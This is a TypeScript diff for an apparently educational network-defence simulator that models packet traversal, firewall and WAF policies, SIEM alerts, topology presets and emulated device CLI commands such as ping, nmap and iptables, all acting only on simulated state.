+          frames: curLink.frames + 1,
+          dropped: curLink.dropped,
+          mbps: Math.min(980, curLink.frames * 12 + 24),
+        };
+      }
+    }
+
+    // Check every node entered up to hopIndex
+    let blockedResult: { nodeId: string; reason: string } | null = null;
+    for (let i = 0; i <= hopIndex; i++) {
+      const hopNode = nodeMap.get(pkt.pathNodeIds[i]);
+      if (!hopNode) continue;
+      if (i === 0 && !hopNode.policies.quarantineHost) continue;
+
+      // VPN Gateway blocks unauthenticated external exploit traffic unless explicitly allowed
+      if (
+        hopNode.type === 'vpn-gateway' &&
+        pkt.srcIp.startsWith('203.') &&
+        pkt.protocol !== 'HTTPS'
+      ) {
+        blockedResult = {
+          nodeId: hopNode.id,
+          reason: `VPN Concentrator rejected unauthenticated ${pkt.protocol} tunnel attempt on ${hopNode.hostname}`,
+        };
+        break;
+      }
+
+      // Load Balancer burst rate-limiter blocks SYN_FLOOD when DPI is active
+      if (
+        hopNode.type === 'load-balancer' &&
+        hopNode.policies.enableDpi &&
+        pkt.protocol === 'SYN_FLOOD'
+      ) {
+        blockedResult = {
+          nodeId: hopNode.id,
+          reason: `L7 Load Balancer rate-limited SYN_FLOOD burst on ${hopNode.hostname}`,
+        };
+        break;
+      }
+
+      const evalRes = evaluateNodePolicy(hopNode, pkt);
+      if (evalRes.blocked) {
+        blockedResult = { nodeId: hopNode.id, reason: evalRes.reason || 'Blocked by policy' };
+        break;
+      }
+    }
+
+    if (blockedResult) {
+      blockedDelta += 1;
+      const bNode = nodeMap.get(blockedResult.nodeId);
+      if (bNode && bNode.interfaces[0]) {
+        bumpIf(bNode.id, bNode.interfaces[0], 'dropped');
+      }
+      if (hopIndex > 0) {
+        const prevId = pkt.pathNodeIds[hopIndex - 1];
+        const link = state.links.find(
+          (l) =>
+            (l.srcNodeId === prevId && l.dstNodeId === blockedResult!.nodeId) ||
+            (l.srcNodeId === blockedResult!.nodeId && l.dstNodeId === prevId)
+        );
+        if (link) {
+          const curLink = nextLinkStats[link.id] || { frames: 1, dropped: 0, mbps: 12 };
+          nextLinkStats[link.id] = { ...curLink, dropped: curLink.dropped + 1 };
+        }
+      }
+      const blockedPkt: NetworkPacket = {
+        ...pkt,
+        progress: nextProgress,
+        currentHopIndex: hopIndex,
+        verdict: 'blocked',
+        blockedByNodeId: blockedResult.nodeId,
+        blockReason: blockedResult.reason,
+      };
+      newSessions.push({
+        id: `nat-${pkt.id}`,
+        srcIpPort: `${pkt.srcIp}:${pkt.srcPort}`,
+        natIp: resolveNatIp(pkt),
+        dstIpPort: `${pkt.dstIp}:${pkt.dstPort}`,
+        protocol: pkt.protocol,
+        state: 'DROPPED',
+        timestamp: pkt.timestamp,
+      });
+      if (pkt.protocol !== 'HTTPS') {
+        newAlerts.push({
+          id: `alert-blk-${Date.now().toString(36)}-${pkt.seq}`,
+          timestamp: pkt.timestamp,
+          sourceNodeId: blockedResult.nodeId,
+          sourceHostname: bNode?.hostname || blockedResult.nodeId,
+          severity: 'HIGH',
+          code: 'POLICY_BLOCKED',
+          message: blockedResult.reason,
+          pathNodeIds: pkt.pathNodeIds,
+        });
+      }
+      historyUpdates.set(blockedPkt.id, blockedPkt);
+      continue;
+    }
+
+    if (nextProgress >= 100) {
+      const dstNode = nodeMap.get(pkt.dstNodeId);
+      const isMalicious = pkt.protocol !== 'HTTPS';
+      let finalVerdict: PacketVerdict = 'delivered';
+
+      if (dstNode?.type === 'honeypot') {
+        alertedDelta += 1;
+        finalVerdict = 'alerted';
+        newAlerts.push({
+          id: `alert-${Date.now().toString(36)}-${pkt.seq}`,
+          timestamp: pkt.timestamp,
+          sourceNodeId: dstNode.id,
+          sourceHostname: dstNode.hostname,
+          severity: 'CRITICAL',
+          code: 'DECEPTION_TRIGGERED',
+          message: `Honeypot ${dstNode.hostname} trapped ${pkt.protocol} probe from ${pkt.srcIp}`,
+          pathNodeIds: pkt.pathNodeIds,
+        });
+      } else if (dstNode && isMalicious) {
+        dstNode.health = Math.max(0, dstNode.health - 12);
+        if (dstNode.health <= 65) dstNode.compromised = true;
+        alertedDelta += 1;
+        if (dstNode.type === 'siem') finalVerdict = 'alerted';
+        newAlerts.push({
+          id: `alert-imp-${Date.now().toString(36)}-${pkt.seq}`,
+          timestamp: pkt.timestamp,
+          sourceNodeId: dstNode.id,
+          sourceHostname: dstNode.hostname,
+          severity: 'HIGH',
+          code: 'ENDPOINT_IMPACT',
+          message: `${pkt.protocol} payload impacted ${dstNode.hostname} (${dstNode.ip})`,
+          pathNodeIds: pkt.pathNodeIds,
+        });
+      }
+
+      newSessions.push({
+        id: `nat-${pkt.id}`,
+        srcIpPort: `${pkt.srcIp}:${pkt.srcPort}`,
+        natIp: resolveNatIp(pkt),
+        dstIpPort: `${pkt.dstIp}:${pkt.dstPort}`,
+        protocol: pkt.protocol,
+        state: 'ESTABLISHED',
+        timestamp: pkt.timestamp,
+      });
+
+      deliveredDelta += 1;
+      const finalPkt: NetworkPacket = {
+        ...pkt,
+        progress: 100,
+        currentHopIndex: pkt.pathNodeIds.length - 1,
+        verdict: finalVerdict,
+      };
+      historyUpdates.set(finalPkt.id, finalPkt);
+      continue;
+    }
+
+    const movingPkt: NetworkPacket = {
+      ...pkt,
+      progress: nextProgress,
+      currentHopIndex: hopIndex,
+    };
+    updatedPackets.push(movingPkt);
+    historyUpdates.set(movingPkt.id, movingPkt);
+  }
+
+  const nextHistory = state.packetHistory.map((h) => historyUpdates.get(h.id) || h);
+
+  return {
+    ...state,
+    nodes: nextNodes,
+    packets: updatedPackets,
+    packetHistory: nextHistory,
+    interfaceStats: nextIfStats,
+    linkStats: nextLinkStats,
+    siemAlerts: [...newAlerts, ...(state.siemAlerts || [])].slice(0, 30),
+    natSessions: [...newSessions, ...(state.natSessions || [])].slice(0, 25),
+    stats: {
+      totalSent: state.stats.totalSent,
+      delivered: state.stats.delivered + deliveredDelta,
+      blocked: state.stats.blocked + blockedDelta,
+      alerted: state.stats.alerted + alertedDelta,
+    },
+  };
+}
+
+export function createInitialTopology(presetId: TopologyPresetId): NetworkSimulationState {
+  if (presetId === 'zero-trust-cloud') {
+    const nodes: NetworkNode[] = [
+      createHardwareNode('attacker', 70, 175, { id: 'n-att', hostname: 'wan-threat-01', ip: '203.0.113.50' }),
+      createHardwareNode('waf', 270, 175, { id: 'n-waf', hostname: 'edge-waf-01', ip: '10.10.1.5' }),
+      createHardwareNode('firewall', 470, 175, {
+        id: 'n-fw',
+        hostname: 'zt-ngfw-01',
+        ip: '10.10.2.1',
+        policies: { ...createDefaultPolicies('firewall'), enableDpi: true, blockCloudMetadata: true },
+      }),
+      createHardwareNode('web-server', 680, 95, { id: 'n-app', hostname: 'k8s-ingress-01', ip: '10.10.10.20' }),
+      createHardwareNode('database', 880, 95, { id: 'n-db', hostname: 'vault-rds-01', ip: '10.10.20.50' }),
+      createHardwareNode('siem', 680, 265, { id: 'n-siem', hostname: 'soc-siem-01', ip: '10.10.99.10' }),
+    ];
+    const links: NetworkLink[] = [
+      { id: 'l1', srcNodeId: 'n-att', srcPort: 'eth0', dstNodeId: 'n-waf', dstPort: 'in0', medium: 'fiber', bandwidth: '10Gbps', latencyMs: 12 },
+      { id: 'l2', srcNodeId: 'n-waf', srcPort: 'out0', dstNodeId: 'n-fw', dstPort: 'untrust0', medium: 'fiber', bandwidth: '10Gbps', latencyMs: 2 },
+      { id: 'l3', srcNodeId: 'n-fw', srcPort: 'trust0', dstNodeId: 'n-app', dstPort: 'eth0', medium: 'encrypted-vpn', bandwidth: '10Gbps', latencyMs: 3 },
+      { id: 'l4', srcNodeId: 'n-app', srcPort: 'eth0', dstNodeId: 'n-db', dstPort: 'eth0', medium: 'encrypted-vpn', bandwidth: '10Gbps', latencyMs: 2 },
+      { id: 'l5', srcNodeId: 'n-fw', srcPort: 'mgmt0', dstNodeId: 'n-siem', dstPort: 'eth0', medium: 'ethernet', bandwidth: '1Gbps', latencyMs: 1 },
+    ];
+    return {
+      presetId,
+      nodes,
+      links,
+      packets: [],
+      packetHistory: [],
+      nextSeq: 1,
+      stats: { totalSent: 0, delivered: 0, blocked: 0, alerted: 0 },
+    };
+  }
+
+  if (presetId === 'corporate-lan') {
+    const nodes: NetworkNode[] = [
+      createHardwareNode('attacker', 70, 180, { id: 'n-att', hostname: 'rogue-laptop', ip: '10.20.0.44' }),
+      createHardwareNode('switch', 270, 180, { id: 'n-sw', hostname: 'access-sw-24', ip: '10.20.0.2', vlan: 'VLAN 20' }),
+      createHardwareNode('router', 470, 180, { id: 'n-rtr', hostname: 'core-rtr-01', ip: '10.20.0.1' }),
+      createHardwareNode('firewall', 670, 100, { id: 'n-fw', hostname: 'internal-fw', ip: '10.20.5.1' }),
+      createHardwareNode('database', 870, 100, { id: 'n-db', hostname: 'ad-dc-vault', ip: '10.20.50.10' }),
+      createHardwareNode('siem', 670, 270, { id: 'n-siem', hostname: 'lan-siem-01', ip: '10.20.99.10' }),
+    ];
+    const links: NetworkLink[] = [
+      { id: 'l1', srcNodeId: 'n-att', srcPort: 'eth0', dstNodeId: 'n-sw', dstPort: 'gi0/1', medium: 'ethernet', bandwidth: '1Gbps', latencyMs: 1 },
+      { id: 'l2', srcNodeId: 'n-sw', srcPort: 'gi0/2', dstNodeId: 'n-rtr', dstPort: 'lan0', medium: 'fiber', bandwidth: '10Gbps', latencyMs: 1 },
+      { id: 'l3', srcNodeId: 'n-rtr', srcPort: 'dmz0', dstNodeId: 'n-fw', dstPort: 'untrust0', medium: 'fiber', bandwidth: '10Gbps', latencyMs: 2 },
+      { id: 'l4', srcNodeId: 'n-fw', srcPort: 'trust0', dstNodeId: 'n-db', dstPort: 'eth0', medium: 'fiber', bandwidth: '10Gbps', latencyMs: 2 },
+      { id: 'l5', srcNodeId: 'n-rtr', srcPort: 'wan0', dstNodeId: 'n-siem', dstPort: 'eth0', medium: 'ethernet', bandwidth: '1Gbps', latencyMs: 2 },
+    ];
+    return {
+      presetId,
+      nodes,
+      links,
+      packets: [],
+      packetHistory: [],
+      nextSeq: 1,
+      stats: { totalSent: 0, delivered: 0, blocked: 0, alerted: 0 },
+    };
+  }
+
+  // Default: 'enterprise-dmz'
+  const nodes: NetworkNode[] = [
+    createHardwareNode('attacker', 60, 180, { id: 'n-att', hostname: 'kali-red-01', ip: '203.0.113.50' }),
+    createHardwareNode('router', 240, 180, { id: 'n-rtr', hostname: 'edge-isr-01', ip: '10.0.0.1' }),
+    createHardwareNode('firewall', 420, 180, {
+      id: 'n-fw',
+      hostname: 'ngfw-01',
+      ip: '10.0.1.1',
+      policies: { ...createDefaultPolicies('firewall'), blockOwaspSqliXss: false, dropExternal5432: true },
+    }),
+    createHardwareNode('waf', 600, 95, {
+      id: 'n-waf',
+      hostname: 'edge-waf-01',
+      ip: '10.0.5.10',
+      policies: { ...createDefaultPolicies('waf'), blockOwaspSqliXss: false },
+    }),
+    createHardwareNode('switch', 600, 275, { id: 'n-sw', hostname: 'core-sw-01', ip: '10.0.10.2', vlan: 'VLAN 10' }),
+    createHardwareNode('web-server', 785, 95, { id: 'n-web', hostname: 'app-prod-01', ip: '10.0.10.20' }),
+    createHardwareNode('database', 960, 95, { id: 'n-db', hostname: 'db-vault-01', ip: '10.0.20.50' }),
+    createHardwareNode('siem', 785, 275, { id: 'n-siem', hostname: 'siem-soc-01', ip: '10.0.99.10' }),
+  ];
+
+  const links: NetworkLink[] = [
+    { id: 'l1', srcNodeId: 'n-att', srcPort: 'eth0', dstNodeId: 'n-rtr', dstPort: 'wan0', medium: 'fiber', bandwidth: '10Gbps', latencyMs: 14 },
+    { id: 'l2', srcNodeId: 'n-rtr', srcPort: 'dmz0', dstNodeId: 'n-fw', dstPort: 'untrust0', medium: 'fiber', bandwidth: '10Gbps', latencyMs: 2 },
+    { id: 'l3', srcNodeId: 'n-fw', srcPort: 'trust0', dstNodeId: 'n-waf', dstPort: 'in0', medium: 'fiber', bandwidth: '10Gbps', latencyMs: 1 },
+    { id: 'l4', srcNodeId: 'n-waf', srcPort: 'out0', dstNodeId: 'n-web', dstPort: 'eth0', medium: 'ethernet', bandwidth: '10Gbps', latencyMs: 1 },
+    { id: 'l5', srcNodeId: 'n-web', srcPort: 'eth0', dstNodeId: 'n-db', dstPort: 'eth0', medium: 'encrypted-vpn', bandwidth: '10Gbps', latencyMs: 2 },
+    { id: 'l6', srcNodeId: 'n-fw', srcPort: 'mgmt0', dstNodeId: 'n-sw', dstPort: 'gi0/1', medium: 'ethernet', bandwidth: '1Gbps', latencyMs: 1 },
+    { id: 'l7', srcNodeId: 'n-sw', srcPort: 'gi0/2', dstNodeId: 'n-siem', dstPort: 'eth0', medium: 'ethernet', bandwidth: '1Gbps', latencyMs: 1 },
+  ];
+
+  return {
+    presetId,
+    nodes,
+    links,
+    packets: [],
+    packetHistory: [],
+    nextSeq: 1,
+    stats: { totalSent: 0, delivered: 0, blocked: 0, alerted: 0 },
+  };
+}
+
+export function runDeviceCliCommand(
+  state: NetworkSimulationState,
+  nodeId: string,
+  rawCmd: string
+): { output: string[]; nextState?: NetworkSimulationState } {
+  const node = state.nodes.find((n) => n.id === nodeId);
+  if (!node) return { output: ['Error: No device selected.'] };
+
+  const cmd = rawCmd.trim();
+  const parts = cmd.split(/\s+/);
+  const bin = (parts[0] || '').toLowerCase();
+
+  if (bin === 'help') {
+    return {
+      output: [
+        'Available commands:',
+        '  ping <ip>                              - Test L3 reachability along topology links',
+        '  traceroute <ip>                        - Trace hop-by-hop path to destination IP',
+        '  nmap -sV <ip>                          - Probe listening services on target host',
+        '  show ip route                          - Display connected subnets and next hops',
+        '  show firewall rules                    - Display active policies and ACL rules',
+        '  iptables -A INPUT -s <ip> -j DROP      - Add live ingress DROP rule on this host',
+        '  tcpdump -i eth0                        - Inspect recent frames touching this device',
+      ],
+    };
+  }
+
+  if (bin === 'ping') {
+    const targetIp = parts[1];
+    const target = state.nodes.find((n) => n.ip === targetIp);
+    if (!target) return { output: [`ping: ${targetIp || ''}: Host unreachable or unknown IP`] };
+    const path = findShortestPath(state.nodes, state.links, node.id, target.id);
+    if (path.length === 0) {
+      return { output: [`PING ${target.ip}: 0% received (No physical link path from ${node.hostname})`] };
+    }
+    const rtt = (path.length - 1) * 2.4;
+    return {
+      output: [
+        `PING ${target.ip} (${target.hostname}) 56(84) bytes of data.`,
+        `64 bytes from ${target.ip}: icmp_seq=1 ttl=${64 - path.length} time=${rtt.toFixed(1)} ms`,
+        `64 bytes from ${target.ip}: icmp_seq=2 ttl=${64 - path.length} time=${(rtt + 0.3).toFixed(1)} ms`,
+        `--- ${target.ip} ping statistics: 2 transmitted, 2 received, 0% packet loss ---`,
+      ],
+    };
+  }
+
+  if (bin === 'traceroute') {
+    const targetIp = parts[1];
+    const target = state.nodes.find((n) => n.ip === targetIp);
+    if (!target) return { output: [`traceroute: unknown host ${targetIp || ''}`] };
+    const path = findShortestPath(state.nodes, state.links, node.id, target.id);
+    if (path.length === 0) return { output: ['* * * No route to host'] };
+    return {
+      output: [
+        `traceroute to ${target.ip} (${target.hostname}), 30 hops max`,
+        ...path.map((id, idx) => {
+          const hop = state.nodes.find((n) => n.id === id)!;
+          return ` ${idx + 1}  ${hop.hostname} (${hop.ip})  ${((idx + 1) * 1.8).toFixed(2)} ms`;
+        }),
+      ],
+    };
+  }
+
+  if (bin === 'nmap') {
+    const targetIp = parts[parts.length - 1];
+    const target = state.nodes.find((n) => n.ip === targetIp);
+    if (!target) return { output: [`Nmap: Failed to resolve "${targetIp}"`] };
+    return {
+      output: [
+        `Starting Nmap 7.95 scan against ${target.hostname} (${target.ip})`,
+        'PORT     STATE  SERVICE',
+        ...target.listeningPorts.map(
+          (p) => `${String(p).padEnd(8)} open   ${p === 5432 ? 'postgresql' : p === 443 ? 'https' : p === 80 ? 'http' : p === 22 ? 'ssh' : 'app-svc'}`
+        ),
+      ],
+    };
+  }
+
+  if (cmd.toLowerCase().startsWith('show ip route')) {
+    const neighborIds = state.links
+      .filter((l) => l.srcNodeId === node.id || l.dstNodeId === node.id)
+      .map((l) => (l.srcNodeId === node.id ? l.dstNodeId : l.srcNodeId));
+    return {
+      output: [
+        `Routing Table for ${node.hostname} (${node.ip})`,
+        `C   ${node.cidr} is directly connected (${node.interfaces[0] || 'eth0'})`,
+        ...neighborIds.map((nid) => {
+          const nb = state.nodes.find((n) => n.id === nid);
+          return nb ? `O   ${nb.cidr} via ${nb.ip} (${nb.hostname})` : '';
+        }).filter(Boolean),
+      ],
+    };
+  }
+
+  if (cmd.toLowerCase().startsWith('show firewall rules')) {
+    const p = node.policies;
+    return {
+      output: [
+        `Security Policy on ${node.hostname}:`,
+        `  OWASP SQLi/XSS Block: ${p.blockOwaspSqliXss ? 'ENABLED' : 'DISABLED'}`,
+        `  Drop External :5432 : ${p.dropExternal5432 ? 'ENABLED' : 'DISABLED'}`,
+        `  Block IMDSv1 SSRF   : ${p.blockCloudMetadata ? 'ENABLED' : 'DISABLED'}`,
+        `  DPI Anomaly Engine  : ${p.enableDpi ? 'ENABLED' : 'DISABLED'}`,
+        `  Host Quarantine     : ${p.quarantineHost ? 'ACTIVE' : 'OFF'}`,
+        ...(p.customAclRules.length > 0
+          ? p.customAclRules.map((r) => `  ACL [${r.action}] src=${r.srcIp} dport=${r.dstPort} proto=${r.protocol}`)
+          : ['  (no custom iptables/ACL rules)']),
+      ],
+    };
+  }
+
+  if (bin === 'iptables') {
+    const sIdx = parts.indexOf('-s');
+    const jIdx = parts.indexOf('-j');
+    const srcIp = sIdx >= 0 ? parts[sIdx + 1] : null;
+    const action = jIdx >= 0 ? parts[jIdx + 1]?.toUpperCase() : 'DROP';
+    if (!srcIp || action !== 'DROP') {
+      return { output: ['Usage: iptables -A INPUT -s <ip> -j DROP'] };
+    }
+    const newRule: AclRule = {
+      id: `acl-${Date.now().toString(36)}`,
+      action: 'DENY',
+      srcIp,
+      dstPort: 'ANY',
+      protocol: 'ANY',
+      description: `CLI iptables DROP ${srcIp}`,
+    };
+    const nextState: NetworkSimulationState = {
+      ...state,
+      nodes: state.nodes.map((n) =>
+        n.id === node.id
+          ? {
+              ...n,
+              policies: {
+                ...n.policies,
+                customAclRules: [...n.policies.customAclRules, newRule],
+              },
+            }
+          : n
+      ),
+    };
+    return {
+      output: [`[OK] Added DROP rule for source ${srcIp} on ${node.hostname}`],
+      nextState,
+    };
+  }
+
+  if (bin === 'tcpdump') {
+    const recent = state.packetHistory
+      .filter((p) => p.pathNodeIds.includes(node.id))
+      .slice(0, 6);
+    if (recent.length === 0) {
+      return { output: [`tcpdump: listening on ${node.interfaces[0] || 'eth0'} (no frames captured yet)`] };
+    }
+    return {
+      output: [
+        `tcpdump: captured ${recent.length} recent frame(s) on ${node.hostname}:`,
+        ...recent.map(
+          (p) => `${p.timestamp} IP ${p.srcIp}.${p.srcPort} > ${p.dstIp}.${p.dstPort}: ${p.protocol} [${p.verdict.toUpperCase()}]`
+        ),
+      ],
+    };
+  }
+
+  return { output: [`sh: ${bin}: command not found (type 'help')`] };
+}
